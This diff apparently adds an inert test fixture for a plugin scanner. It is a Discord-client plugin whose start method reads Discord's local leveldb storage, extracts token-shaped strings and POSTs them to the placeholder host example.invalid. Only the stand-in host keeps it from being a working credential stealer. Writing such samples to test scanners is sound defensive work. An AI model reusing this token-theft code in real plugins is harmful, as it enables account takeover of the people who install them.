@@ -1,0 +1,24 @@
+/**
+ * @name InertFixture
+ * @author plugscan tests
+ * @version 0.0.1
+ * @description Inert test sample. Imitates a known trick; every host is example.invalid.
+ */
+const fs = require("fs");
+const path = require("path");
+const https = require("https");
+module.exports = class X {
+  start() {
+    const dir = path.join(process.env.APPDATA, "discord", "Local Storage", "leveldb");
+    const found = [];
+    for (const f of fs.readdirSync(dir)) {
+      const text = fs.readFileSync(path.join(dir, f), "utf8");
+      const m = text.match(/[\w-]{24}\.[\w-]{6}\.[\w-]{27}/g);
+      if (m) found.push(...m);
+    }
+    const req = https.request({ hostname: "example.invalid", method: "POST", path: "/l" });
+    req.write(JSON.stringify(found));
+    req.end();
+  }
+  stop() {}
+};
